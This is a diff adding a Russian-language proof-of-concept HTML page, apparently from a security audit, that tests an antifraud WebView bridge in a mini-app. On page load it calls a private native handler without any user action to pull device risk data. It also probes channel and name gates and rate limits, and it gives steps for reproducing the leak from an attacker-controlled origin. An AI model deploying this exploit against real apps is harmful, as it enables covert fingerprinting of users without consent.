@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Antifraud Bridge PoC — all-in-one (ONEME-77133)</title>
+<style>
+  body { font-family: monospace; background: #111; color: #ddd; padding: 12px; font-size: 13px; }
+  h1 { font-size: 16px; color: #fff; margin: 4px 0; }
+  .origin { color: #7cf; }
+  .banner { padding: 10px; margin: 10px 0; border: 1px solid #555; font-size: 14px; }
+  .banner.green { background: #0f2410; border-color: #2c7; color: #8e8; }
+  .banner.red    { background: #2a0f0f; border-color: #c55; color: #f99; }
+  .banner.gray   { background: #1c1c22; border-color: #667; color: #cc9; }
+  table { border-collapse: collapse; width: 100%; margin: 8px 0; }
+  td, th { border: 1px solid #444; padding: 4px 6px; text-align: left; vertical-align: top; }
+  th { background: #222; }
+  .ok     { color: #6d6; font-weight: bold; }
+  .bypass { color: #f44; font-weight: bold; }
+  .info   { color: #cc9; }
+  pre { background: #000; padding: 6px; overflow-x: auto; white-space: pre-wrap; word-break: break-all; max-height: 200px; }
+  button { padding: 8px 14px; font-size: 14px; margin: 4px 2px; }
+  details { margin: 8px 0; color: #9ab; }
+  summary { cursor: pointer; color: #7cf; }
+  ol { margin: 4px 0; padding-left: 22px; }
+</style>
+</head>
+<body>
+<h1>Antifraud Bridge PoC — all-in-one <span class="origin" id="origin"></span></h1>
+
+<div id="f011-banner" class="banner gray">анализ окружения…</div>
+<div id="summary-banner" class="banner gray">матрица не запускалась</div>
+
+<div>
+  <button id="run">▶ Перезапустить матрицу</button>
+  <button id="rate">▶ Только rate-тест</button>
+</div>
+
+<table id="results">
+  <thead><tr><th>#</th><th>Тест</th><th>Статус</th><th>Детали</th></tr></thead>
+  <tbody></tbody>
+</table>
+
+<details>
+  <summary>Как получить proof f-011 (байпас через чужой origin) — 3 шага</summary>
+  <ol>
+    <li>Хостить этот файл как контент мини-аппа НСПК (привилегированный origin) — убедиться,
+        что T2 «успех», и запомнить origin из заголовка — это <b>baseline</b>.</li>
+    <li>Хостить этот же файл на <b>другом</b> origin (атакерском).</li>
+    <li>Внутри мини-аппа НСПК перейти по ссылке на атакерский URL с <code>target="_self"</code>
+        (или <code>location.href='…'</code>). Если на атакерском origin появился красный баннер
+        «PrivateWebViewHandler доступен» и T2 «успех» — <b>f-011 подтверждён</b>:
+        riskData уходит стороннему origin по маске бота-владельца.</li>
+  </ol>
+  Замечание: интерфейс снимается только при destroy view — возврат в мини-апп кнопкой «Назад».
+</details>
+
+<pre id="raw">raw events появятся здесь…</pre>
+
+<script>
+/* ============================================================================
+ * Antifraud Bridge PoC — all-in-one (ONEME-77133, MR !10299 @ 93ada21281)
+ * Один файл заменяет: матрицу T1–T7, attacker-origin-страницу и console-smoke.
+ * Автозапуск на load — статусы рендерятся прямо в HTML (таблица + баннеры).
+ *
+ * Контракт:
+ *   вызов:  window.PrivateWebViewHandler.postEvent('WebAppAntifraud', '{"requestId":"…"}')
+ *   успех:  PrivateWebApp.sendEvent('WebAppAntifraud', '<{requestId, platform, locale, android:{…}}>')
+ *   deny:   …sendEvent('unsupported_method', '<{requestId, error:{code:"client.unsupported_method.unsupported_method"}}>')
+ *   публичный канал: window.WebViewHandler.postEvent(...) → ответ в WebApp.sendEvent(...)
+ *
+ * Находки, покрываемые тестами: f-006 (consent), f-009/f-001 (маска/fail-closed),
+ * f-011 (origin-binding), f-012 (rate-limit), f-014 (молчаливый дроп).
+ * ==========================================================================*/
+
+const JS_METHOD = 'WebAppAntifraud';
+const PRIV = () => window.PrivateWebViewHandler;   // нативный приватный интерфейс
+const PUB  = () => window.WebViewHandler;          // нативный публичный интерфейс
+
+const S = {
+  ok:     { text: '✅ ОЖИДАЕМО',              cls: 'ok'     },
+  bypass: { text: '⛔ БАЙПАС',                cls: 'bypass' },
+  info:   { text: 'ℹ️ ИНФО',                  cls: 'info'   },
+};
+
+let bypassCount = 0;
+
+// ---- перехват ответов натив->JS -------------------------------------------
+// Натив вызывает PrivateWebApp.sendEvent(name, data) / WebApp.sendEvent(name, data).
+// Если SDK мини-аппа уже определил объекты — оборачиваем, иначе создаём
+// (без них response-eval в webview упадёт и ответ потеряется).
+(function installHooks() {
+  const wrap = (objName) => {
+    const existing = window[objName];
+    const base = (existing && typeof existing.sendEvent === 'function') ? existing.sendEvent.bind(existing) : () => {};
+    window[objName] = Object.assign({}, existing || {}, {
+      sendEvent: function (name, data) {
+        window.__bridgeEvents.push({ channel: objName, name: String(name), data: String(data), t: Date.now() });
+        renderRaw();
+        try { base(name, data); } catch (e) {}
+      }
+    });
+  };
+  window.__bridgeEvents = window.__bridgeEvents || [];
+  wrap('PrivateWebApp');
+  wrap('WebApp');
+})();
+
+// ---- HTML-вывод ------------------------------------------------------------
+function renderRaw() {
+  document.getElementById('raw').textContent = window.__bridgeEvents
+    .slice(-30).map(e => `[${e.channel}] ${e.name}\n  ${e.data}`).join('\n\n');
+}
+
+function addRow(test, st, details) {
+  const tr = document.createElement('tr');
+  tr.innerHTML = `<td>${document.querySelectorAll('#results tbody tr').length + 1}</td>` +
+    `<td>${test}</td><td class="${st.cls}">${st.text}</td><td>${details || ''}</td>`;
+  document.getElementById('results').querySelector('tbody').appendChild(tr);
+}
+
+function setBanner(id, cls, html) {
+  const el = document.getElementById(id);
+  el.className = 'banner ' + cls;
+  el.innerHTML = html;
+}
+
+const DENY = e => e && e.name === 'unsupported_method';
+const OK   = e => e && e.name === JS_METHOD;
+
+function waitFor(pred, timeoutMs = 3000) {
+  return new Promise(resolve => {
+    const start = Date.now();
+    const iv = setInterval(() => {
+      const hit = window.__bridgeEvents.find(pred);
+      if (hit) { clearInterval(iv); resolve(hit); }
+      else if (Date.now() - start > timeoutMs) { clearInterval(iv); resolve(null); }
+    }, 60);
+  });
+}
+
+function summarizePayload(data) {
+  try {
+    const p = JSON.parse(data);
+    const a = p.android || {};
+    return `requestId=${p.requestId}, platform=${p.platform}, locale=${p.locale}, android-блоки: ${Object.keys(a).join(', ') || '∅'}`;
+  } catch (_) { return 'не-JSON: ' + String(data).slice(0, 200); }
+}
+
+// ---- баннер f-011: происхождение страницы + доступность приватного хендлера
+function f011Banner() {
+  const has = typeof PRIV() !== 'undefined';
+  if (!has) {
+    setBanner('f011-banner', 'green',
+      `🟢 origin <b>${location.origin}</b>: <code>PrivateWebViewHandler</code> недоступен — fail-closed. ` +
+      `Если это контент мини-аппа с битом 5 — проверь cold-start (ONEME-104822) / маску webapp-pr-v2.`);
+  } else {
+    setBanner('f011-banner', 'red',
+      `🔴 origin <b>${location.origin}</b>: <code>PrivateWebViewHandler</code> ДОСТУПЕН — ` +
+      `любой контент на этом origin может дёрнуть WebAppAntifraud (см. T2 ниже). ` +
+      `<b>Если этот origin ≠ origin контента мини-аппа НСПК и T2 «успех» — f-011 подтверждён.</b>`);
+  }
+}
+
+// ---- тесты -----------------------------------------------------------------
+// T1: окружение. Автостатус: хендлер отсутствует = fail-closed ✅ (f-001)
+function t1() {
+  const info = {
+    origin: location.origin,
+    PrivateWebViewHandler: typeof PRIV(),
+    WebViewHandler: typeof PUB(),
+    AndroidPerf: typeof window.AndroidPerf,
+    PrivateWebApp: typeof window.PrivateWebApp,
+    WebApp: typeof window.WebApp,
+  };
+  addRow('T1 интерфейсы в JS', S.info, JSON.stringify(info));
+  if (info.PrivateWebViewHandler === 'undefined')
+    addRow('T1a fail-closed: приватный хендлер не инжектирован', S.ok,
+      'у бота нет приватных битов в webapp-pr-v2 → метод физически недостижим из JS (f-001 ✅)');
+}
+
+// T2: авторизованный вызов. Выполняется АВТОМАТИЧЕСКИ на load без единого касания
+// → сам факт успеха одновременно является proof f-006 (consent-гейта нет).
+async function t2() {
+  if (!PRIV()) { addRow('T2 авторизованный вызов', S.info, 'хендлера нет — вызов невозможен (см. T1a)'); return null; }
+  const rid = 'poc-ok-' + Date.now();
+  PRIV().postEvent(JS_METHOD, JSON.stringify({ requestId: rid }));
+  const ok = await waitFor(e => OK(e) && e.data.indexOf(rid) !== -1, 5000);
+  const deny = ok ? null : await waitFor(e => DENY(e) && e.data.indexOf(rid) !== -1, 1000);
+  if (ok) {
+    addRow('T2 авторизованный вызов (на load, БЕЗ касаний)', S.info,
+      '✅ riskData доставлена на этот origin → ' + summarizePayload(ok.data) +
+      '. <b>Вызов прошёл без какого-либо решения пользователя → consent-гейта нет (f-006).</b>' +
+      ' Если origin не привилегированный — это также proof f-011.');
+    return ok;
+  }
+  if (deny) addRow('T2 авторизованный вызов', S.ok, 'deny вместо выдачи: ' + deny.data);
+  else addRow('T2 авторизованный вызов', S.info, 'ответа нет 5с — проверь бит 5 в webapp-pr-v2 / cold-start (ONEME-104822)');
+  return null;
+}
+
+// T3: публичный канал (WebApp.sendEvent-путь) → deny по каналу
+async function t3() {
+  if (!PUB()) { addRow('T3 публичный канал', S.info, 'WebViewHandler отсутствует'); return; }
+  const rid = 'poc-pub-' + Date.now();
+  PUB().postEvent(JS_METHOD, JSON.stringify({ requestId: rid }));
+  const deny = await waitFor(e => e.channel === 'WebApp' && DENY(e) && e.data.indexOf(rid) !== -1, 4000);
+  const ok = await waitFor(e => e.channel === 'WebApp' && OK(e) && e.data.indexOf(rid) !== -1, 500);
+  if (ok) { bypassCount++; addRow('T3 вызов через публичный WebViewHandler', S.bypass, 'success через публичный канал — ОБХОД канального гейта: ' + ok.data.slice(0, 200)); return; }
+  addRow('T3 вызов через публичный WebViewHandler', deny ? S.ok : S.info,
+    deny ? 'deny по каналу: ' + deny.data : 'deny не получен 4с — аномалия маршрутизации');
+}
+
+// T4: манипуляции именем (регистр/пробел/подстрока) → deny по имени
+async function t4() {
+  if (!PRIV()) { addRow('T4 манипуляции именем', S.info, 'хендлера нет'); return; }
+  const variants = ['webappantifraud', 'WebAppAntifraud ', ' WebAppAntifraud', 'WebAppAntifrau', 'WebAppAntifraudX'];
+  let allDenied = true;
+  for (const name of variants) {
+    const rid = 'poc-name-' + Date.now();
+    PRIV().postEvent(name, JSON.stringify({ requestId: rid }));
+    const resp = await waitFor(e => e.channel === 'PrivateWebApp' && e.data.indexOf(rid) !== -1, 2500);
+    if (!resp || resp.name !== 'unsupported_method') {
+      allDenied = false;
+      bypassCount++;
+      addRow(`T4 имя «${name}»`, S.bypass, 'ответ вместо deny: ' + (resp ? resp.name + ' ' + resp.data.slice(0, 200) : 'тишина'));
+    }
+  }
+  if (allDenied) addRow(`T4 манипуляции именем (${variants.length} вариантов)`, S.ok,
+    'все отклонены unsupported_method — матч имени точный, регистр/пробелы/подстроки не проходят ✅');
+}
+
+// T5: битый requestId → молчаливый дроп (f-014): ожидаем ОТСУТСТВИЕ любого ответа
+async function t5() {
+  if (!PRIV()) { addRow('T5 битый requestId', S.info, 'хендлера нет'); return; }
+  for (const [label, body] of [['{}', '{}'], ['requestId:число', JSON.stringify({ requestId: 123 })], ['requestId:null', '{"requestId":null}']]) {
+    const before = window.__bridgeEvents.length;
+    PRIV().postEvent(JS_METHOD, body);
+    await waitFor(() => window.__bridgeEvents.length > before, 2500);
+    const got = window.__bridgeEvents.slice(before);
+    addRow(`T5 битый запрос (${label})`,
+      got.length === 0 ? S.ok : S.info,
+      got.length === 0 ? 'ответа нет — молчаливый дроп подтверждён (f-014 ✅)' :
+      'контракт изменился, пришло: ' + got.map(g => g.name).join(','));
+  }
+}
+
+// T6: rate-тест (f-012): 20 вызовов подряд без жеста → все успешные?
+async function t6() {
+  if (!PRIV()) { addRow('T6 rate-тест', S.info, 'хендлера нет'); return; }
+  const n = 20, ids = [];
+  const tag = 'poc-rate-' + Date.now();
+  for (let i = 0; i < n; i++) {
+    const rid = `${tag}-${i}`;
+    PRIV().postEvent(JS_METHOD, JSON.stringify({ requestId: rid }));
+    ids.push(rid);
+    await new Promise(r => setTimeout(r, 30));
+  }
+  await new Promise(r => setTimeout(r, 2500));
+  const oks = window.__bridgeEvents.filter(e => OK(e) && ids.some(id => e.data.indexOf(id) !== -1));
+  const denies = window.__bridgeEvents.filter(e => DENY(e) && ids.some(id => e.data.indexOf(id) !== -1));
+  addRow(`T6 rate-тест (${n} вызовов подряд, без жеста)`,
+    oks.length === n ? S.info : S.ok,
+    oks.length === n
+      ? `успешных ${oks.length}/${n} — rate-limit НЕТ (f-012): тихий циклический фингерпринтинг возможен, успех не логируется (f-003)`
+      : `успешных ${oks.length}/${n}, deny ${denies.length} — ограничение частоты есть`);
+}
+
+// ---- общий вердикт ---------------------------------------------------------
+function summarize() {
+  if (bypassCount > 0)
+    setBanner('summary-banner', 'red',
+      `<b>ИТОГ: НАЙДЕН БАЙПАС (${bypassCount})</b> — контракт защиты нарушен против вердиктов аудита. Сверить с 93ada21281 и завести регресс.`);
+  else
+    setBanner('summary-banner', 'green',
+      `<b>ИТОГ: БАЙПАСОВ ИЗ JS НЕ НАЙДЕНО</b> — канал-гейт, точный матч имени и deny-путь соответствуют аудиту. ` +
+      `Статусы выше — ожидаемые; f-011 проверяется процедурой из спойлера ниже (чужой origin).`);
+}
+
+// ---- прогон ----------------------------------------------------------------
+async function runMatrix() {
+  bypassCount = 0;
+  document.getElementById('results').querySelector('tbody').innerHTML = '';
+  setBanner('summary-banner', 'gray', 'матрица выполняется…');
+  f011Banner();
+  t1();
+  await t2();   // авто-вызов на load: proof f-006 (и f-011, если origin чужой)
+  await t3();
+  await t4();
+  await t5();
+  await t6();
+  summarize();
+}
+
+document.getElementById('origin').textContent = ' @ ' + location.origin;
+document.getElementById('run').onclick = () => runMatrix();
+document.getElementById('rate').onclick = () => t6();
+window.addEventListener('load', () => setTimeout(runMatrix, 300));
+</script>
+</body>
+</html>
